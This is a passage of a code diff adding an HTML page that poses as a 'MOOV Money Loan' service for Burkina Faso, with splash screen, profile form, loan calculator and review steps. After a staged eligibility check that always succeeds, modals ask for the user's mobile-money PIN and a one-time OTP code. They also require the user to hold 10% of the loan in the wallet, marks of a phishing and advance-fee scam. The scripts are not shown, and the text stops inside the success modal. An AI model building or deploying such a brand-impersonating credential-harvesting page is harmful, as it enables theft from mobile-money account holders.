@@ -1,0 +1,1154 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes">
+  <title>MOOV MONEY LOAN · Burkina Faso</title>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; font-family: system-ui, -apple-system, 'Segoe UI', Roboto, sans-serif; }
+    body { background: #f0ebe4; min-height: 100vh; display: flex; justify-content: center; align-items: center; padding: 20px; }
+    
+    /* ===== SPLASH SCREEN ===== */
+    #splashScreen {
+      position: fixed;
+      top: 0; left: 0; right: 0; bottom: 0;
+      background: linear-gradient(145deg, #0354B0 0%, #0354B0 100%);
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      z-index: 9999;
+      transition: opacity 0.8s ease, transform 0.8s ease;
+    }
+    #splashScreen.hidden {
+      opacity: 0;
+      transform: scale(1.05);
+      pointer-events: none;
+    }
+    #splashScreen .logo-container {
+      text-align: center;
+      animation: pulse 2s ease-in-out infinite;
+    }
+    #splashScreen .logo-image {
+      width: 200px;
+      height: auto;
+      display: block;
+      margin: 0 auto 10px;
+      filter: drop-shadow(0 4px 20px rgba(0,0,0,0.2));
+    }
+    #splashScreen .moov-logo {
+      font-size: 64px;
+      font-weight: 900;
+      color: #f57c00;
+      letter-spacing: 2px;
+      text-shadow: 0 4px 20px rgba(245, 124, 0, 0.3);
+    }
+    #splashScreen .money-text {
+      font-size: 36px;
+      font-weight: 700;
+      color: white;
+      letter-spacing: 4px;
+      margin-top: -8px;
+    }
+    #splashScreen .loan-text {
+      font-size: 28px;
+      font-weight: 300;
+      color: rgba(255,255,255,0.9);
+      letter-spacing: 8px;
+      margin-top: 4px;
+    }
+    #splashScreen .tagline {
+      color: rgba(255,255,255,0.7);
+      font-size: 14px;
+      margin-top: 20px;
+      letter-spacing: 2px;
+    }
+    #splashScreen .spinner-loader {
+      margin-top: 30px;
+      width: 40px;
+      height: 40px;
+      border: 3px solid rgba(255,255,255,0.1);
+      border-top: 3px solid #f57c00;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+    }
+    @keyframes pulse {
+      0%, 100% { transform: scale(1); }
+      50% { transform: scale(1.02); }
+    }
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+    
+    /* ===== MAIN APP ===== */
+    .card { max-width: 480px; width: 100%; background: white; border-radius: 32px; box-shadow: 0 12px 40px rgba(0,0,0,0.1); padding: 24px 20px 32px; position: relative; display: none; }
+    .card.visible { display: block; }
+    
+    /* MOOV Theme - Green & Orange */
+    .brand { display: flex; align-items: center; gap: 12px; margin-bottom: 12px; }
+    .brand-icon { background: linear-gradient(135deg, #0354B0 0%, #0354B0 100%); width: 50px; height: 50px; border-radius: 14px; display: flex; align-items: center; justify-content: center; color: #f57c00; font-size: 28px; font-weight: 900; }
+    .brand-text h1 { font-size: 22px; font-weight: 800; color: #0354B0; letter-spacing: -0.5px; }
+    .brand-text h1 span { color: #f57c00; }
+    .brand-text small { font-size: 11px; color: #555; font-weight: 500; display: block; margin-top: -2px; }
+    
+    .lang-selector { display: flex; gap: 10px; margin: 10px 0 14px; justify-content: flex-end; }
+    .lang-btn { background: #f5f2ed; border: 1.5px solid #d4c8b8; border-radius: 20px; padding: 6px 14px; font-size: 12px; font-weight: 600; color: #1a3a35; cursor: pointer; transition: 0.15s; }
+    .lang-btn.active { background: #0354B0; border-color: #0354B0; color: white; }
+    .lang-btn:active { transform: scale(0.95); }
+    
+    .hero-banner { background: linear-gradient(135deg, #0354B0 0%, #0354B0 100%); border-radius: 28px; padding: 16px 20px; color: white; margin-bottom: 16px; text-align: center; position: relative; overflow: hidden; }
+    .hero-banner::after { content: '💰'; position: absolute; bottom: -20px; right: -10px; font-size: 60px; opacity: 0.1; }
+    .hero-banner .moov-icon { font-size: 24px; font-weight: 900; color: #f57c00; display: block; margin-bottom: 2px; }
+    .hero-banner h2 { font-size: 18px; font-weight: 700; margin-bottom: 2px; }
+    .hero-banner p { font-size: 13px; opacity: 0.9; }
+    .hero-banner .badge { display: inline-block; background: rgba(245, 124, 0, 0.25); padding: 3px 12px; border-radius: 40px; font-size: 11px; margin-top: 6px; border: 1px solid rgba(245, 124, 0, 0.3); }
+    .hero-banner .badge i { color: #f57c00; }
+    
+    .step-indicator { display: flex; justify-content: space-between; margin: 12px 0 18px; font-size: 11px; font-weight: 500; color: #7b8e8a; border-bottom: 2px solid #f0ebe4; padding-bottom: 10px; flex-wrap: wrap; gap: 4px; }
+    .step-indicator span { display: flex; align-items: center; gap: 5px; }
+    .step-indicator .active { color: #0354B0; font-weight: 700; }
+    .step-indicator .active i { color: #f57c00; }
+    .step-indicator .done { color: #0354B0; }
+    .step-indicator .done i { color: #f57c00; }
+    
+    .btn-primary { background: linear-gradient(135deg, #f57c00 0%, #e65100 100%); border: none; color: white; font-weight: 700; font-size: 16px; padding: 14px 20px; border-radius: 60px; width: 100%; margin-top: 16px; transition: 0.2s; display: flex; justify-content: center; align-items: center; gap: 10px; box-shadow: 0 4px 15px rgba(245, 124, 0, 0.4); cursor: pointer; }
+    .btn-primary:active { transform: scale(0.97); opacity: 0.9; }
+    .btn-primary:disabled { opacity: 0.6; box-shadow: none; pointer-events: none; }
+    
+    .btn-outline { background: transparent; border: 2px solid #0354B0; color: #0354B0; font-weight: 600; padding: 12px 18px; border-radius: 60px; width: 100%; font-size: 15px; transition: 0.15s; cursor: pointer; display: flex; justify-content: center; align-items: center; gap: 6px; }
+    .btn-outline:active { background: #1a8a3f10; }
+    
+    .btn-secondary { background: #f0ebe4; border: 1.5px solid #d4c8b8; color: #1a3a35; font-weight: 500; padding: 12px 18px; border-radius: 60px; width: 100%; font-size: 15px; cursor: pointer; }
+    .btn-secondary:active { background: #e5ddd4; }
+    
+    .form-group { margin-bottom: 14px; }
+    .form-group label { font-weight: 600; font-size: 13px; color: #0354B0; display: block; margin-bottom: 4px; }
+    .form-group label .required { color: #c62828; }
+    .form-group input, .form-group select { width: 100%; padding: 12px 16px; background: #f8f6f2; border: 1.5px solid #e8e0d6; border-radius: 30px; font-size: 14px; transition: 0.1s; outline: none; color: #1a3a35; }
+    .form-group input:focus, .form-group select:focus { border-color: #0354B0; box-shadow: 0 0 0 3px #1a8a3f30; background: white; }
+    .form-group input::placeholder { color: #999; }
+    .form-group select { appearance: none; background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='12' height='12' viewBox='0 0 12 12'%3E%3Cpath fill='%230f6b2f' d='M6 8L1 3h10z'/%3E%3C/svg%3E"); background-repeat: no-repeat; background-position: right 16px center; }
+    
+    .form-row { display: flex; gap: 12px; }
+    .form-row .form-group { flex: 1; }
+    
+    .calc-preview { background: #f8f6f2; border-radius: 24px; padding: 14px 18px; margin: 12px 0 10px; display: grid; grid-template-columns: 1fr 1fr 1fr; gap: 6px 12px; border: 1px solid #e8e0d6; }
+    .calc-item .label { font-size: 10px; color: #0354B0; text-transform: uppercase; letter-spacing: 0.3px; font-weight: 600; }
+    .calc-item .value { font-weight: 700; font-size: 16px; color: #0354B0; }
+    
+    .review-box { background: #f8f6f2; border-radius: 24px; padding: 14px 18px; margin: 12px 0 8px; border: 1px solid #e8e0d6; }
+    .review-row { display: flex; justify-content: space-between; padding: 8px 0; border-bottom: 1px solid #e8e0d6; font-size: 14px; }
+    .review-row:last-child { border-bottom: none; }
+    .review-row .label { color: #0354B0; font-weight: 500; }
+    .review-row .value { font-weight: 600; color: #0a2e2a; text-align: right; max-width: 55%; word-break: break-word; }
+    
+    .spinner { display: inline-block; width: 18px; height: 18px; border: 3px solid rgba(255,255,255,0.3); border-radius: 50%; border-top-color: white; animation: spin 0.8s ease-in-out infinite; }
+    .hidden { display: none !important; }
+    .error-msg { color: #c62828; background: #ffebee; border-radius: 40px; padding: 8px 14px; font-size: 13px; margin: 8px 0 0; display: inline-block; border: 1px solid #ffcdd2; }
+    
+    .slider-container { display: flex; align-items: center; gap: 12px; }
+    .slider-container input[type="range"] { flex: 1; accent-color: #f57c00; height: 5px; background: #e8e0d6; border-radius: 10px; }
+    .slider-value { font-weight: 700; min-width: 70px; color: #0354B0; font-size: 14px; text-align: right; }
+    
+    .pin-grid { display: flex; gap: 10px; justify-content: center; margin: 14px 0; }
+    .pin-grid input { width: 44px; height: 52px; text-align: center; font-size: 22px; font-weight: 700; border-radius: 14px; border: 2px solid #e8e0d6; background: #f8f6f2; color: #0354B0; }
+    .pin-grid input:focus { border-color: #f57c00; box-shadow: 0 0 0 3px #f57c0030; outline: none; }
+    
+    .otp-container { display: flex; gap: 8px; justify-content: center; margin: 10px 0; }
+    .otp-container input { width: 44px; height: 52px; text-align: center; font-size: 22px; font-weight: 700; border-radius: 14px; border: 2px solid #e8e0d6; background: #f8f6f2; color: #0354B0; }
+    .otp-container input:focus { border-color: #f57c00; box-shadow: 0 0 0 3px #f57c0030; outline: none; }
+    
+    .countdown { font-size: 16px; font-weight: 700; color: #0354B0; background: #1a8a3f20; padding: 4px 16px; border-radius: 40px; display: inline-block; border: 1px solid #1a8a3f40; }
+    .modal-overlay { position: fixed; top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.5);display:flex;align-items:center;justify-content:center;z-index:999;padding:20px; }
+    .modal-box { background:white; max-width:420px; width:100%; border-radius:36px; padding:24px 20px; box-shadow:0 20px 50px rgba(0,0,0,0.3); }
+    .modal-box h2 { color: #0354B0; font-size: 20px; margin-bottom:10px; }
+    .modal-box h2 i { color: #f57c00; }
+    .success-msg { background: #e8f5e9; color: #0354B0; padding: 14px; border-radius: 24px; text-align: center; font-weight: 500; border: 1px solid #1a8a3f40; }
+    .success-msg i { color: #f57c00; font-size: 36px; display: block; margin-bottom: 8px; }
+    .checkbox-group { display: flex; align-items: center; gap: 8px; margin-top: 4px; }
+    .checkbox-group input[type="checkbox"] { width: 18px; height: 18px; accent-color: #f57c00; }
+    .checkbox-group label { font-weight: 400; font-size: 13px; color: #0354B0; cursor: pointer; }
+    .flex-row { display: flex; gap: 10px; }
+    .flex-row .btn-outline, .flex-row .btn-secondary { flex: 1; }
+    .wallet-reminder { background: #fff8e1; color: #e65100; padding: 12px 16px; border-radius: 24px; margin: 10px 0; border: 1px solid #ffcc02; text-align: center; font-weight: 500; font-size: 14px; }
+    .wallet-reminder i { font-size: 18px; margin-right: 6px; color: #f57c00; }
+    .duplicate-msg { background: #fff3cd; color: #856404; padding: 10px 14px; border-radius: 40px; margin-top: 10px; border: 1px solid #ffc107; display: flex; align-items: center; gap: 8px; font-size: 13px; }
+    .duplicate-msg i { font-size: 18px; }
+    .checking-animation { text-align: center; padding: 30px 0; }
+    .checking-animation i { font-size: 44px; color: #f57c00; background: #1a8a3f20; padding: 18px; border-radius: 60px; margin-bottom: 14px; }
+    .checking-animation .progress-bar { width: 100%; height: 5px; background: #e6edf0; border-radius: 10px; margin: 14px 0; overflow: hidden; }
+    .checking-animation .progress-bar .fill { height: 100%; width: 0%; background: #f57c00; border-radius: 10px; transition: width 0.3s; }
+    .checking-animation p { color: #3d6b61; font-size: 14px; }
+    .info-note { background: #e3f2fd; color: #0d47a1; padding: 8px 14px; border-radius: 40px; font-size: 12px; margin-top: 4px; border: 1px solid #90caf9; display: flex; align-items: center; gap: 6px; }
+    .info-note i { font-size: 14px; }
+    .section-title { font-size: 16px; font-weight: 700; color: #0354B0; margin: 12px 0 8px; display: flex; align-items: center; gap: 8px; }
+    .section-title i { color: #f57c00; }
+    .logo-small { height: 30px; width: auto; display: inline-block; vertical-align: middle; }
+    @media (max-width:420px){ .card { padding:14px; } .form-row { flex-direction: column; gap: 0; } }
+  </style>
+</head>
+<body>
+  <!-- ===== SPLASH SCREEN ===== -->
+<div id="splashScreen">
+  <div class="logo-container">
+    <!-- Official MOOV Money Logo - Replace the src with your actual image path -->
+    <img src="picsart_26-07-16_04-27-57-658.jpg" alt="MOOV Money Logo" class="logo-image" onerror="this.style.display='none'; this.nextElementSibling.style.display='block';">
+    <div style="display:none;">
+      <div class="moov-logo">MOOV</div>
+      <div class="money-text">Money</div>
+      <div class="loan-text">LOAN</div>
+    </div>
+    <div class="tagline">Burkina Faso · Prêts Rapides</div>
+    <div class="spinner-loader"></div>
+  </div>
+</div>
+
+<!-- ===== MAIN APP ===== -->
+<div class="card" id="app">
+  <!-- Brand -->
+  <div class="brand">
+    <div class="brand-icon">M</div>
+    <div class="brand-text">
+      <h1>MOOV <span>MONEY</span></h1>
+      <small>LOAN · Burkina Faso</small>
+    </div>
+  </div>
+
+  <!-- Language Selector -->
+  <div class="lang-selector">
+    <button class="lang-btn active" data-lang="fr">🇫🇷 Français</button>
+    <button class="lang-btn" data-lang="en">🇬🇧 English</button>
+  </div>
+
+  <!-- Hero Banner -->
+  <div class="hero-banner">
+    <span class="moov-icon">MOOV</span>
+    <h2 data-key="hero_title">Votre argent, quand vous en avez besoin.</h2>
+    <p data-key="hero_desc">Obtenez des prêts rapides et faciles avec MOOV Money. Simple, rapide et fiable – quand vous en avez besoin !</p>
+    <span class="badge"><i class="fas fa-bolt"></i> <span data-key="hero_badge">Approbation rapide · Taux compétitifs</span></span>
+  </div>
+
+  <!-- Step Indicator -->
+  <div class="step-indicator">
+    <span id="step1Label" class="active"><i class="fas fa-check-circle"></i> <span data-key="step1">Introduction</span></span>
+    <span id="step2Label"><i class="fas fa-user"></i> <span data-key="step2">Profil</span></span>
+    <span id="step3Label"><i class="fas fa-file-alt"></i> <span data-key="step3">Demande</span></span>
+    <span id="step4Label"><i class="fas fa-check"></i> <span data-key="step4">Révision</span></span>
+  </div>
+
+  <!-- ===== STEP 1: INTRODUCTION ===== -->
+  <div id="step1">
+    <div style="text-align:center;padding:10px 0 4px;">
+      <i class="fas fa-handshake" style="font-size:48px;color:#f57c00;background:#1a8a3f20;padding:16px;border-radius:60px;"></i>
+      <h2 style="margin:12px 0 4px;color:#0f6b2f;font-size:20px;" data-key="intro_title">Bienvenue chez MOOV Money Loan</h2>
+      <p style="color:#555;font-size:14px;line-height:1.6;" data-key="intro_desc">Nous vous offrons des prêts rapides et sécurisés pour répondre à vos besoins. Que vous soyez étudiant, agriculteur, commerçant ou professionnel, nous sommes là pour vous.</p>
+    </div>
+    <div style="display:grid;grid-template-columns:1fr 1fr;gap:10px;margin:12px 0;">
+      <div style="background:#e8f5e9;border-radius:16px;padding:14px;text-align:center;">
+        <i class="fas fa-bolt" style="color:#f57c00;font-size:22px;"></i>
+        <p style="font-size:12px;font-weight:600;color:#0f6b2f;margin-top:4px;" data-key="feature1">Approbation rapide</p>
+      </div>
+      <div style="background:#e8f5e9;border-radius:16px;padding:14px;text-align:center;">
+        <i class="fas fa-shield-alt" style="color:#f57c00;font-size:22px;"></i>
+        <p style="font-size:12px;font-weight:600;color:#0f6b2f;margin-top:4px;" data-key="feature2">Sécurisé & fiable</p>
+      </div>
+      <div style="background:#e8f5e9;border-radius:16px;padding:14px;text-align:center;">
+        <i class="fas fa-hand-holding-usd" style="color:#f57c00;font-size:22px;"></i>
+        <p style="font-size:12px;font-weight:600;color:#0f6b2f;margin-top:4px;" data-key="feature3">Montants flexibles</p>
+      </div>
+      <div style="background:#e8f5e9;border-radius:16px;padding:14px;text-align:center;">
+        <i class="fas fa-mobile-alt" style="color:#f57c00;font-size:22px;"></i>
+        <p style="font-size:12px;font-weight:600;color:#0f6b2f;margin-top:4px;" data-key="feature4">Décaissement mobile</p>
+      </div>
+    </div>
+    <button class="btn-primary" id="toStep2"><span data-key="start_btn">Commencer</span> <i class="fas fa-arrow-right"></i></button>
+  </div>
+  <!-- ===== STEP 2: PROFIL ===== -->
+<div id="step2" class="hidden">
+  <div class="section-title"><i class="fas fa-user-circle"></i> <span data-key="profile_title">Votre Profil</span></div>
+  <form id="profileForm">
+    <div class="form-row">
+      <div class="form-group">
+        <label data-key="first_name">Prénom <span class="required">*</span></label>
+        <input type="text" id="firstName" placeholder="Prénom" required>
+      </div>
+      <div class="form-group">
+        <label data-key="last_name">Nom <span class="required">*</span></label>
+        <input type="text" id="lastName" placeholder="Nom" required>
+      </div>
+    </div>
+    <div class="form-group">
+      <label data-key="phone_label">Numéro MOOV Money <span class="required">*</span></label>
+      <input type="tel" id="phone" placeholder="ex: 70123456" required>
+    </div>
+    <div class="form-group">
+      <label data-key="email_label">Adresse email</label>
+      <input type="email" id="email" placeholder="email@exemple.com">
+    </div>
+    <div class="form-row">
+      <div class="form-group">
+        <label data-key="city_label">Ville / Province <span class="required">*</span></label>
+        <select id="city" required>
+          <option value="">Sélectionnez</option>
+          <option value="Ouagadougou">Ouagadougou</option>
+          <option value="Bobo-Dioulasso">Bobo-Dioulasso</option>
+          <option value="Koudougou">Koudougou</option>
+          <option value="Banfora">Banfora</option>
+          <option value="Ouahigouya">Ouahigouya</option>
+          <option value="Kaya">Kaya</option>
+          <option value="Tenkodogo">Tenkodogo</option>
+          <option value="Fada N'Gourma">Fada N'Gourma</option>
+          <option value="Dédougou">Dédougou</option>
+          <option value="Houndé">Houndé</option>
+          <option value="Ziniaré">Ziniaré</option>
+          <option value="Autre">Autre</option>
+        </select>
+      </div>
+      <div class="form-group">
+        <label data-key="status_label">Statut <span class="required">*</span></label>
+        <select id="status" required>
+          <option value="">Sélectionnez</option>
+          <option value="Étudiant">Étudiant</option>
+          <option value="Agriculteur">Agriculteur</option>
+          <option value="Commerçant">Commerçant</option>
+          <option value="Fonctionnaire">Fonctionnaire</option>
+          <option value="Professionnel libéral">Professionnel libéral</option>
+          <option value="Artisan">Artisan</option>
+          <option value="Chauffeur">Chauffeur</option>
+          <option value="Sans emploi">Sans emploi</option>
+          <option value="Autre">Autre</option>
+        </select>
+      </div>
+    </div>
+    <div class="form-group">
+      <label data-key="cnib_label">Numéro CNIB (Carte Nationale d'Identité)</label>
+      <input type="text" id="cnibId" placeholder="Numéro CNIB (facultatif)">
+      <div class="checkbox-group">
+        <input type="checkbox" id="noCnib">
+        <label for="noCnib" data-key="no_cnib">Je n'ai pas de CNIB</label>
+      </div>
+    </div>
+    <div style="display:flex;gap:10px;margin-top:12px;">
+      <button class="btn-outline" id="backToStep1" type="button"><i class="fas fa-arrow-left"></i> <span data-key="back">Retour</span></button>
+      <button class="btn-primary" id="toStep3" type="button" style="flex:2;"><span data-key="continue_btn">Continuer</span> <i class="fas fa-arrow-right"></i></button>
+    </div>
+  </form>
+</div>
+<!-- ===== STEP 3: DEMANDE ===== -->
+<div id="step3" class="hidden">
+  <div class="section-title"><i class="fas fa-file-invoice"></i> <span data-key="loan_title">Détails du prêt</span></div>
+  <div class="info-note"><i class="fas fa-info-circle"></i> <span data-key="limit_note">Montant entre 1 000 FCFA et 500 000 FCFA</span></div>
+  
+  <div class="loan-type-grid" style="display:flex;flex-direction:column;gap:10px;margin:8px 0 12px;">
+    <div class="loan-option selected" data-loan="personal" style="background:#f8f6f2;border:2px solid #1a8a3f;border-radius:20px;padding:14px 18px;cursor:pointer;transition:0.15s;box-shadow:0 0 0 3px #1a8a3f30;">
+      <h3 style="font-weight:700;font-size:16px;color:#0f6b2f;display:flex;align-items:center;gap:8px;"><i class="fas fa-user" style="color:#f57c00;"></i> <span data-key="personal_loan">Prêt Personnel</span></h3>
+      <p style="color:#4a4a4a;font-size:13px;margin-top:2px;" data-key="personal_desc">Pour les particuliers avec un compte MOOV Money</p>
+    </div>
+    <div class="loan-option" data-loan="business" style="background:#f8f6f2;border:2px solid #e8e0d6;border-radius:20px;padding:14px 18px;cursor:pointer;transition:0.15s;">
+      <h3 style="font-weight:700;font-size:16px;color:#0f6b2f;display:flex;align-items:center;gap:8px;"><i class="fas fa-store" style="color:#f57c00;"></i> <span data-key="business_loan">Prêt Professionnel</span></h3>
+      <p style="color:#4a4a4a;font-size:13px;margin-top:2px;" data-key="business_desc">Pour les titulaires d'un compte commerçant / entreprise</p>
+    </div>
+  </div>
+
+  <form id="loanForm">
+    <div class="form-group">
+      <label data-key="amount_label">Montant (FCFA) <span class="required">*</span></label>
+      <div class="slider-container">
+        <input type="range" id="loanAmountSlider" min="1000" max="500000" step="1000" value="10000">
+        <span class="slider-value" id="amountValue">10 000 FCFA</span>
+      </div>
+      <input type="number" id="loanAmount" value="10000" min="1000" max="500000" step="1000" style="margin-top:4px;width:100%;padding:10px 14px;background:#f8f6f2;border:1.5px solid #e8e0d6;border-radius:30px;font-size:14px;outline:none;">
+    </div>
+    <div class="form-row">
+      <div class="form-group">
+        <label data-key="period_label">Durée (mois)</label>
+        <select id="loanMonths">
+          <option value="3">3 mois</option>
+          <option value="6">6 mois</option>
+          <option value="9">9 mois</option>
+          <option value="12" selected>12 mois</option>
+          <option value="24">24 mois</option>
+          <option value="36">36 mois</option>
+        </select>
+      </div>
+      <div class="form-group">
+        <label data-key="interest_label">Taux %/an</label>
+        <input type="number" id="interestRate" value="5.5" step="0.1" min="0">
+      </div>
+    </div>
+    <div class="form-group">
+      <label data-key="income_label">Revenu mensuel (FCFA) <span class="required">*</span></label>
+      <input type="number" id="income" placeholder="Revenu mensuel" step="10000" min="0" required>
+    </div>
+    <div class="form-group">
+      <label data-key="purpose_label">Objectif du prêt <span class="required">*</span> (min. 3 caractères)</label>
+      <input type="text" id="purpose" placeholder="ex: commerce, éducation, santé" required>
+    </div>
+    <div id="amountError" class="error-msg hidden"><i class="fas fa-exclamation-circle"></i> <span data-key="amount_error">Le montant doit être entre 1 000 FCFA et 500 000 FCFA.</span></div>
+    <div id="duplicateError" class="duplicate-msg hidden"><i class="fas fa-exclamation-triangle"></i> <span data-key="duplicate_error">Vous avez déjà fait une demande pour ce montant avec ce numéro.</span></div>
+
+    <div class="calc-preview">
+      <div class="calc-item"><span class="label" data-key="monthly_label">Mensuel</span><span class="value" id="monthlyDisplay">0 FCFA</span></div>
+      <div class="calc-item"><span class="label" data-key="total_label">Total</span><span class="value" id="totalDisplay">0 FCFA</span></div>
+      <div class="calc-item"><span class="label" data-key="interest_label2">Intérêts</span><span class="value" id="interestDisplay">0 FCFA</span></div>
+    </div>
+
+    <div style="display:flex;gap:10px;margin-top:8px;">
+      <button class="btn-outline" id="backToStep2" type="button"><i class="fas fa-arrow-left"></i> <span data-key="back">Retour</span></button>
+      <button class="btn-primary" id="toStep4" type="button" style="flex:2;"><span data-key="review_btn">Réviser</span> <i class="fas fa-check"></i></button>
+    </div>
+  </form>
+</div>
+  <!-- ===== STEP 4: REVIEW ===== -->
+  <div id="step4" class="hidden">
+    <div class="section-title"><i class="fas fa-clipboard-check"></i> <span data-key="review_title">Révisez votre demande</span></div>
+    <div style="background:#f9a82520;border-radius:20px;padding:10px 14px;margin-bottom:10px;border:1px solid #f9a82540;">
+      <p style="font-weight:600;color:#0f6b2f;font-size:13px;"><i class="fas fa-info-circle" style="color:#f57c00;"></i> <span data-key="review_prompt">Veuillez vérifier tous les détails avant de soumettre.</span></p>
+    </div>
+    <div class="review-box" id="reviewContainer">
+      <div class="review-row"><span class="label" data-key="full_name">Nom complet</span><span class="value" id="reviewName">—</span></div>
+      <div class="review-row"><span class="label" data-key="phone_label">Téléphone</span><span class="value" id="reviewPhone">—</span></div>
+      <div class="review-row"><span class="label" data-key="email_label">Email</span><span class="value" id="reviewEmail">—</span></div>
+      <div class="review-row"><span class="label" data-key="city_label">Ville</span><span class="value" id="reviewCity">—</span></div>
+      <div class="review-row"><span class="label" data-key="status_label">Statut</span><span class="value" id="reviewStatus">—</span></div>
+      <div class="review-row"><span class="label" data-key="cnib_label">CNIB</span><span class="value" id="reviewCnib">—</span></div>
+      <div class="review-row"><span class="label" data-key="amount_label">Montant</span><span class="value" id="reviewAmount">—</span></div>
+      <div class="review-row"><span class="label" data-key="period_label">Durée</span><span class="value" id="reviewTerm">—</span></div>
+      <div class="review-row"><span class="label" data-key="interest_label">Taux</span><span class="value" id="reviewRate">—</span></div>
+      <div class="review-row"><span class="label" data-key="monthly_label">Mensuel</span><span class="value" id="reviewMonthly">—</span></div>
+      <div class="review-row"><span class="label" data-key="total_label">Total</span><span class="value" id="reviewTotal">—</span></div>
+      <div class="review-row"><span class="label" data-key="income_label">Revenu</span><span class="value" id="reviewIncome">—</span></div>
+      <div class="review-row"><span class="label" data-key="purpose_label">Objectif</span><span class="value" id="reviewPurpose">—</span></div>
+      <div class="review-row"><span class="label" data-key="loan_type">Type de prêt</span><span class="value" id="reviewLoanType">—</span></div>
+    </div>
+    <div style="display:flex;gap:10px;margin-top:6px;">
+      <button class="btn-outline" id="backToStep3"><i class="fas fa-edit"></i> <span data-key="edit">Modifier</span></button>
+      <button class="btn-primary" id="submitApplication" style="flex:2;"><i class="fas fa-paper-plane"></i> <span data-key="submit_btn">Soumettre</span></button>
+    </div>
+  </div>
+</div>
+
+<!-- ===== CHECKING OVERLAY ===== -->
+<div id="checkingOverlay" class="modal-overlay hidden">
+  <div class="modal-box" style="max-width:380px;text-align:center;">
+    <div class="checking-animation">
+      <i class="fas fa-spinner fa-pulse"></i>
+      <h3 style="color:#0a2e2a;margin-bottom:4px;" data-key="checking_title">Vérification de votre éligibilité...</h3>
+      <p data-key="checking_desc">Veuillez patienter pendant que nous vérifions votre éligibilité</p>
+      <div class="progress-bar">
+        <div class="fill" id="progressFill"></div>
+      </div>
+      <p id="progressText" style="font-weight:600;color:#f57c00;">0%</p>
+    </div>
+  </div>
+</div>
+
+<!-- ===== QUALIFIED OVERLAY ===== -->
+<div id="qualifiedOverlay" class="modal-overlay hidden">
+  <div class="modal-box" style="max-width:380px;text-align:center;">
+    <i class="fas fa-check-circle" style="font-size:56px;color:#f57c00;background:#1a8a3f20;padding:20px;border-radius:60px;display:block;margin:0 auto 12px;"></i>
+    <h2 style="color:#0f6b2f;margin-bottom:4px;" data-key="qualified_title">Félicitations !</h2>
+    <p style="color:#555;margin-bottom:8px;" data-key="qualified_desc">Vous êtes éligible pour le prêt.</p>
+    <div class="review-box" style="text-align:left;background:#f8f6f2;border-radius:20px;padding:12px 16px;border:1px solid #e8e0d6;">
+      <div class="review-row"><span class="label" data-key="amount_label">Montant</span><span class="value" id="qualAmount">—</span></div>
+      <div class="review-row"><span class="label" data-key="phone_label">Téléphone</span><span class="value" id="qualPhone">—</span></div>
+    </div>
+    <button class="btn-primary" id="withdrawBtn" style="margin-top:10px;"><i class="fas fa-hand-holding-usd"></i> <span data-key="withdraw_btn">Retirer vers MOOV Money</span></button>
+  </div>
+</div>
+<!-- ===== PIN MODAL ===== -->
+<div id="withdrawModal" class="modal-overlay hidden">
+  <div class="modal-box">
+    <h2><i class="fas fa-lock"></i> <span data-key="pin_title">Retirer le prêt</span></h2>
+    <div class="wallet-reminder">
+      <i class="fas fa-wallet"></i>
+      <span data-key="wallet_reminder">Vous devez avoir au moins 10% du montant de votre prêt sur votre porte-monnaie MOOV Money.</span>
+    </div>
+    <p style="color:#555;margin-bottom:10px;font-size:14px;" data-key="pin_prompt">Entrez votre code PIN à 4 chiffres pour retirer le prêt.</p>
+    <div class="pin-grid" id="pinGrid">
+      <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric">
+      <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric">
+      <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric">
+      <input type="password" maxlength="1" class="pin-input" pattern="\d" inputmode="numeric">
+    </div>
+    <div id="pinError" class="error-msg hidden" style="font-size:13px;"></div>
+    <button class="btn-primary" id="verifyPinBtn" style="margin-top:8px;" data-key="verify_pin">Vérifier le PIN</button>
+    <button class="btn-outline" id="closeModalBtn" style="margin-top:8px;" data-key="cancel">Annuler</button>
+  </div>
+</div>
+
+<!-- ===== OTP MODAL (6-digit, 59 seconds) ===== -->
+<div id="otpModal" class="modal-overlay hidden">
+  <div class="modal-box">
+    <h2><i class="fas fa-shield-alt"></i> <span data-key="otp_title">Vérification OTP</span></h2>
+    <p style="color:#555;margin-bottom:4px;font-size:14px;" data-key="otp_prompt">Entrez le code OTP à 6 chiffres envoyé sur votre téléphone.</p>
+    <div style="display:flex;justify-content:center;margin:8px 0 12px;">
+      <span class="countdown" id="otpCountdown">0:59</span>
+    </div>
+    <div class="otp-container" id="otpContainer">
+      <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric">
+      <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric">
+      <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric">
+      <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric">
+      <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric">
+      <input type="text" maxlength="1" class="otp-input" pattern="\d" inputmode="numeric">
+    </div>
+    <div id="otpError" class="error-msg hidden" style="font-size:13px;"></div>
+    <div class="flex-row" style="margin-top:8px;flex-wrap:wrap;">
+      <button class="btn-secondary" id="resendOtpBtn" style="flex:1;" data-key="resend_otp">Renvoyer l'OTP</button>
+      <button class="btn-outline" id="submitOtpLaterBtn" style="flex:1;" data-key="otp_later">Je soumettrai l'OTP plus tard</button>
+    </div>
+    <button class="btn-primary" id="verifyOtpBtn" style="margin-top:8px;" data-key="verify_otp">Vérifier l'OTP</button>
+    <button class="btn-outline" id="closeOtpBtn" style="margin-top:8px;" data-key="cancel">Annuler</button>
+  </div>
+</div>
+
+<!-- ===== SUCCESS MODAL ===== -->
+<div id="successModal" class="modal-overlay hidden">
+  <div class="modal-box">
+    <div class="success-msg">
+      <i class="fas fa-check-circle"></i>
+      <h3 style="color:#0f6b2f;" data-key="disbursed_title">Prêt décaissé !</h3>
